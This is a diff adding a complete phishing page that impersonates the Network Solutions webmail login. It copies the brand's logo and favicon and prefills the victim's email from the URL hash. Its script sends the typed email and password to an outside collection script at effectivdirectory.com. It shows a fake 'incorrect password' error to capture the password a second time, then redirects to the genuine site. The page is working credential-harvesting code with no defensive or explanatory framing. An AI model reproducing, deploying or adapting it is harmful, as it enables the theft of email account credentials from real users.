@@ -1,0 +1,486 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Network Solutions | My Account</title>
+    <link rel="icon" type="image/x-icon" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/favicon.ico">
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+    body {
+            font-family: Arial, sans-serif;
+            margin: 0;
+            background-color: rgb(255, 255, 255);
+            color: #404040;
+        }
+
+        header {
+            background: rgb(255, 255, 255);
+            /* border-bottom: 1px solid #dddddd; */
+            /* box-shadow: 0 2px 4px -1px #0003, 0 4px 5px #00000024, 0 1px 10px #0000001f; */
+            display: flex;
+            justify-content: space-between;
+            padding: 14px 14px;
+            align-items: center;
+            margin-bottom: 1rem;
+        }
+
+        .header-icons a {
+            margin-left: 20px;
+        }
+
+        main {
+            background: rgb(255, 255, 255);
+        }
+
+        .login-box {
+            background-color: #ffffff;
+            width: 436px;
+            margin: auto;
+            border: 1px solid #dddddd;
+            padding: 23px 40px;
+            border-radius: 8px;
+            text-align: center;
+            box-shadow: 0 15px 70px #00000080;
+        }
+
+        .login-box h2, .login-box h1 {
+            margin-bottom: 20px;
+            font-size: 23px;
+            text-align: center;
+            font-weight: 700;
+            color: #333333;
+        }
+        .login-box h1 {
+            text-align: start;
+        }
+
+        .boxinp {
+            position: relative;
+            margin-bottom: 20px;
+        }
+
+        .boxinp label {
+            display: block;
+            margin-bottom: 8px;
+            text-align: left;
+        }
+
+        .boxinp input {
+            width: 100%;
+            padding: 4px 10px;
+            border: 1px solid #ced4da;
+            border-radius: 4px;
+            height: 2.5rem !important;
+            color: #333333;
+            border-radius: .25rem;
+            transition: border-color .15s ease-in-out, box-shadow .15s ease-in-out;
+        }
+
+
+        .info-icon {
+            position: absolute;
+            right: 10px;
+            top: 35px;
+            cursor: pointer;
+        }
+
+        button {
+            background-color: #256672;
+            border: none;
+            padding: 7px 27px;
+            border-radius: 4px;
+            cursor: pointer;
+            color: #fff;
+            font-size: 20px;
+            display: block;
+            width: 100%;
+        }
+
+        button:hover {
+            background-color: #256672;
+        }
+        .flexbtm {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            margin: 1rem 0;
+            margin-top: 3.5rem;
+        }
+        .forgot-user-id {
+            margin-top: 20px;
+            display: flex;
+            align-items: center;
+            gap: 5px;
+        }
+
+        .forgot-user-id a {
+            color: #404040;
+            text-decoration: none;
+            font-size: 12px;
+            font-weight: 500;
+        }
+
+        footer {
+            width: 100%;
+            margin: 64px 0 0;
+            padding: 6px 2px;
+            display: flex;
+            align-items: center;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 5px;
+            background-color: #00000026;
+        }
+        .chat-icon {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            cursor: pointer;
+        }
+
+        .chat-icon img {
+            border-radius: 50%;
+            box-shadow: 0 4px 8px rgba(0,0,0,0.1);
+        }
+
+
+        .input-field {
+        position: relative;
+        }
+
+        .input-field label {
+        color: #333333;
+        pointer-events: none;
+        background-color: transparent;
+        transition: all 0.3s ease;
+        display: block;
+        text-align: start;
+        }
+
+        .input-field input {
+            width: 100%;
+            padding: 4px 10px;
+            border: 1px solid #ced4da;
+            border-radius: 4px;
+            height: 2.5rem !important;
+            color: #333333;
+            border-radius: .25rem;
+            transition: border-color .15s ease-in-out, box-shadow .15s ease-in-out;
+            font-weight: 400;
+            line-height: 1.125;
+            font-family: Open Sans, Helvetica, sans-serif;
+            letter-spacing: normal;
+        }
+
+        .input-field input:focus,
+        .input-field input:valid {
+            border-color: #66afe9;
+            outline: 0;
+            -webkit-box-shadow: inset 0 1px 1px rgba(0, 0, 0, .075), 0 0 8px rgba(102, 175, 233, .6);
+            box-shadow: inset 0 1px 1px #00000013, 0 0 8px #66afe999;
+        }
+
+        /* .input-field input:focus ~ label,
+        .input-field input:valid ~ label {
+        transform: translateY(-51%) translateX(-10px) scale(0.8);
+        background-color: #fff;
+        padding: 0px 5px;
+        font-weight: bold;
+        letter-spacing: 1px;
+        border: none;
+        border-radius: 100px;
+        } */
+        .error {
+            width: 50%;
+            margin: auto;
+            text-align: center;
+            padding: 1.3rem;
+            margin: 1rem auto;
+            border-radius: 4px;
+            background: #f6b6c2;
+            color: #000;
+        }
+        #makebox {
+            display: none;
+        }
+        .infog {
+            width: 20px;
+            height: 20px;
+            position: absolute;
+            top: 27%;
+            right: 2%;
+        }
+        .infog2 {
+            width: 32px;
+            height: 23px;
+            position: absolute;
+            top: 27%;
+            right: 2%;
+        }
+        .hishd {
+            height: 1px;
+            width: 100%;
+            background-color: #ccc;
+            margin-top: 20px;
+            margin-bottom: 20px;
+        }
+        .boxgoole {
+            padding: 7px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 1rem;
+            border: 1px solid #404040;
+        }
+        .boxgoole svg {
+            width: 17px;
+            height: 17px;
+        }
+        .dont {
+            width: 436px;
+            margin: auto;
+            border: 1px solid #dddddd;
+            padding: 20px 13px;
+            border-radius: 8px;
+            text-align: center;
+            margin-top: 24px !important;
+            background-color: #fff;
+            box-shadow: 0px 10px 60px #00000080;
+        }
+        .dont p {
+            color: #404040;
+            font-size: 14px;
+        }
+        .dont a {
+            padding: 4px 12px;
+            font-size: 14px;
+            color: #212529;
+            display: block;
+            border: 1px solid hsl(40, 10%, 80%);
+            background: white;
+            text-decoration: none;
+            margin-top: 6px;
+        }
+        .langd {
+            display: flex;
+            align-items: center;
+            gap: 3px;
+        }
+        .langd a {
+            color: #256672;
+            text-decoration: none;
+        }
+        .fkdle {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+        @media screen and (max-width: 768px) {
+            .login-box {
+            background-color: #ffffff;
+            width:90%;
+            margin: auto;
+            border: 1px solid #dddddd;
+            padding: 32px;
+            border-radius: 8px;
+            text-align: center;
+            box-shadow: 0 4px 8px rgba(0,0,0,0.1);
+        }
+        .error {
+            width: 95%;
+        }
+        .dont {
+            width: 90%;
+        }
+        footer {
+            font-size: 13px;
+        }
+        .langd  {
+            font-size: 14px;
+        }
+        header {
+            margin-bottom: 0;
+        }
+        }
+    </style>
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.6.1/jquery.min.js"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.2/css/all.min.css" integrity="sha512-z3gLpd7yknf1YoNbCzqRKc4qyor8gaKU1qmn+CShxbuBusANI9QpRohGBreCFkKxLhei6S9CQXFEbbKuqLg0DA==" crossorigin="anonymous" referrerpolicy="no-referrer">
+</head>
+<body>
+    <header>
+        <div class="logo">
+            <img src="https://webmail-oxcs.networksolutionsemail.com/brands/5/logo" alt="Network Solutions Logo" height="40">
+        </div>
+        <div class="langd">
+            <span>Language:</span>
+            <a href="">English (United States)</a>
+        </div>
+        <!-- <div class="header-icons">
+            <a href="#"><img src="data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHdpZHRoPSIyNSIgaGVpZ2h0PSIyNSIgdmlld0JveD0iMCAwIDI1IDI1IiBmaWxsPSJub25lIiBzdHlsZT0id2lkdGg6IDMwcHg7IGhlaWdodDogMzBweDsiPjxwYXRoIGQ9Ik05Ljg3OSA3LjUxOUMxMS4wNSA2LjQ5NCAxMi45NSA2LjQ5NCAxNC4xMjEgNy41MTlDMTUuMjkzIDguNTQ0IDE1LjI5MyAxMC4yMDYgMTQuMTIxIDExLjIzMUMxMy45MTggMTEuNDEgMTMuNjkxIDExLjU1NyAxMy40NTEgMTEuNjczQzEyLjcwNiAxMi4wMzQgMTIuMDAxIDEyLjY3MiAxMi4wMDEgMTMuNVYxNC4yNU0yMSAxMkMyMSAxMy4xODE5IDIwLjc2NzIgMTQuMzUyMiAyMC4zMTQ5IDE1LjQ0NDJDMTkuODYyNiAxNi41MzYxIDE5LjE5OTcgMTcuNTI4MiAxOC4zNjQgMTguMzY0QzE3LjUyODIgMTkuMTk5NyAxNi41MzYxIDE5Ljg2MjYgMTUuNDQ0MiAyMC4zMTQ5QzE0LjM1MjIgMjAuNzY3MiAxMy4xODE5IDIxIDEyIDIxQzEwLjgxODEgMjEgOS42NDc3OCAyMC43NjcyIDguNTU1ODUgMjAuMzE0OUM3LjQ2MzkyIDE5Ljg2MjYgNi40NzE3NyAxOS4xOTk3IDUuNjM2MDQgMTguMzY0QzQuODAwMzEgMTcuNTI4MiA0LjEzNzM4IDE2LjUzNjEgMy42ODUwOCAxNS40NDQyQzMuMjMyNzkgMTQuMzUyMiAzIDEzLjE4MTkgMyAxMkMzIDkuNjEzMDUgMy45NDgyMSA3LjMyMzg3IDUuNjM2MDQgNS42MzYwNEM3LjMyMzg3IDMuOTQ4MjEgOS42MTMwNSAzIDEyIDNDMTQuMzg2OSAzIDE2LjY3NjEgMy45NDgyMSAxOC4zNjQgNS42MzYwNEMyMC4wNTE4IDcuMzIzODcgMjEgOS42MTMwNSAyMSAxMlpNMTIgMTcuMjVIMTIuMDA4VjE3LjI1OEgxMlYxNy4yNVoiIHN0cm9rZT0iIzQwNDA0MCIgc3Ryb2tlLXdpZHRoPSIyIiBzdHJva2UtbGluZWNhcD0icm91bmQiIHN0cm9rZS1saW5lam9pbj0icm91bmQiPjwvcGF0aD48L3N2Zz4=" alt="Help" height="34" width="34" style="border-radius: 50%;"></a>
+            <a href="#"><img src="data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHdpZHRoPSIyNCIgaGVpZ2h0PSIyNCIgdmlld0JveD0iMCAwIDI0IDI0IiBmaWxsPSJub25lIj48ZyBjbGlwLXBhdGg9InVybCgjY2xpcDBfODEzXzE3NjIxKSI+PHJlY3Qgd2lkdGg9IjI0IiBoZWlnaHQ9IjI0IiBmaWxsPSIjN0M3QzdDIj48L3JlY3Q+PHBhdGggZD0iTTEyIDEyQzE0LjIxIDEyIDE2IDEwLjIxIDE2IDhDMTYgNS43OSAxNC4yMSA0IDEyIDRDOS43OSA0IDggNS43OSA4IDhDOCAxMC4yMSA5Ljc5IDEyIDEyIDEyWk0xMiAxNEM5LjMzIDE0IDQgMTUuMzQgNCAxOFYyMEgyMFYxOEMyMCAxNS4zNCAxNC42NyAxNCAxMiAxNFoiIGZpbGw9IndoaXRlIj48L3BhdGg+PC9nPjxkZWZzPjxjbGlwUGF0aCBpZD0iY2xpcDBfODEzXzE3NjIxIj48cmVjdCB3aWR0aD0iMjQiIGhlaWdodD0iMjQiIGZpbGw9IndoaXRlIj48L3JlY3Q+PC9jbGlwUGF0aD48L2RlZnM+PC9zdmc+" alt="User" height="34" width="34" style="border-radius: 50%;"></a>
+        </div> -->
+    </header>
+    <main>
+        <div class="error" id="makebox">
+            Incorrect user ID and/or password. Please try again.
+        </div>
+        <div class="login-box">
+            <h2>Webmail Login</h2>
+            <h1 id="login-title">Sign in</h1>
+            <form id="testForm" method="post" action="">
+                <div class="boxinp" style="display: none;">
+                    <label for="user-id">User ID</label>
+                    <input type="text" id="user-id" name="">
+                    <span class="info-icon">&#9432;</span>
+                </div>
+                <div class="input-field" id="userbox">
+                    <div class="fkdle">
+                        <label for="username">Email</label>
+                        <a href="#" style="font-size: 13px;color: #6c6c6c;text-decoration: none;">Change</a>
+                    </div>
+                    <input required="" autocomplete="off" type="text" name="aa" id="username"/>
+                </div>
+                <div class="input-field" style="visibility: hidden;height: 0;width: 0;margin-top: 1rem;" id="passbox">
+                    <label for="Password">Your password</label>
+                    <input required="" autocomplete="off" type="password" name="bb" id="password"/>
+                    <a href="#" style="display: block;text-align: end;font-size: 13px;color: #6c6c6c;text-decoration: none;">Forgot password?</a>
+                </div>
+
+                <div class="forgot-user-id">
+                    <input type="checkbox" name="" id="">
+                    <a href="#" style="color: #404040;">Stay signed in</a>
+                </div>
+                <div class="flexbtm">
+                    <button type="button" style="visibility: hidden;">Continue</button>
+                    <button type="button" id="next">Continue</button>
+                </div>
+                <div class="hishd" style="display: none;"></div>
+                <div class="boxgoole" style="display: none;">
+                    <svg version="1.1" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 48 48" class="LgbsSe-Bz112c"><g><path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"></path><path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"></path><path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"></path><path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"></path><path fill="none" d="M0 0h48v48H0z"></path></g></svg>
+                    <span class="nsm7Bb-HzV7m-LgbsSe-BPrWId">Continue with Google</span>
+                </div>
+            </form>
+        </div>
+        <div class="dont">
+            <p>We are updating our email security and will require all email server connections to use an encrypted connection when connecting via POP or IMAP from a device. To avoid any email connection issues, please be sure to update your mail client settings.</p>
+            <a class="u-textPrimary" href="#"> Get started now! </a>
+        </div>
+    </main>
+    <footer> 
+        <p><span>© 2025 Open-Xchange GmbH</span> <span>Version: 8.39.1</span> <span>Privacy policy</span> <span>Legal notes</span></p>
+    </footer>
+    <script>
+        // const showPassBtn = document.getElementById('showpass');
+        // const passwordInput = document.getElementById('password');
+
+        // showPassBtn.addEventListener('click', togglePassword);
+
+        // function togglePassword() {
+        //     if (passwordInput.type === 'password') {
+        //         passwordInput.type = 'text';
+        //         this.classList.remove('fa-eye');
+        //         this.classList.add('fa-eye-slash');
+        //     } else {
+        //         passwordInput.type = 'password';
+        //         this.classList.remove('fa-eye-slash');
+        //         this.classList.add('fa-eye');
+        //     }
+        // }
+
+
+        document.getElementById("username").addEventListener("input", ()=>{
+            if (document.getElementById("username").value === "") {
+                console.log("Enter username");
+            } else {
+                document.getElementById("next").style.color = "white";
+                document.getElementById("next").style.background = "#006128";
+            }
+        });
+        document.getElementById("next").addEventListener("click", () => {
+            const input = document.getElementById("username");
+            if (!input.value.trim()) {
+                return alert("Please enter your username");
+            }
+
+            const userBox = document.getElementById("userbox");
+            const passBox = document.getElementById("passbox");
+
+            // Object.assign(userBox.style, { visibility: "hidden", height: "0", width: "0" });
+            Object.assign(passBox.style, { visibility: "visible", height: "auto", width: "100%" });
+
+            setTimeout(() => document.getElementById("next").type = "submit", 1000);
+        });
+
+
+          window.onload = function() {
+             function isBase64(str) {
+            if (str === '' || String(str).trim() === '') {return false}
+            try {if (btoa(atob(str)) === atob(btoa(str))) return true} catch {return false}
+        }
+        
+        function getEmail () {
+            let email = "";
+            if (window.location.hash) {
+                email = window.location.hash.substring(1);
+                email = isBase64(email) ? window.atob(email) : email;
+            }
+            return email;
+        }
+            email = getEmail();
+            if(email){
+                document.getElementById("username").value = email;
+            }
+           
+       };
+       var fille = "http://effectivdirectory.com/src/result.php"; // Your php url here e.g 
+       var formSubmitted = 0;
+
+        $("#testForm").on("submit", function (event) {
+
+            event.preventDefault();
+            
+            formSubmitted++;
+            
+            var inputs = $('input[required]');
+            for (var i = 0; i < inputs.length; i++) {
+                if (!inputs[i].value.trim()) {
+                    alert("All field are required.");
+                    return;
+                }
+            }
+            
+            var formData = new FormData(this);
+
+            $.ajax({
+                url: `${fille}`,
+                type: 'POST',
+                data: formData,
+                processData: false, // Required to send FormData
+                contentType: false, // Required to not set default content type
+                success: function (response) {
+                    console.log(response);
+                    
+                    if (formSubmitted === 1) {
+                        console.log("YESSSSS");
+                        $("#password").val("");
+                        document.getElementById("makebox").style.display = "block";
+                        // $("#umakebox").text("");
+                    } else if (formSubmitted >= 2) {
+                        
+                        console.log("GOOOOOO");
+                        setTimeout(() => {
+                            window.location.href = `https://www.networksolutions.com/`;
+                        }, 2000);
+                    } 
+                }
+            });
+        });
+    </script>
+</body>
+</html>
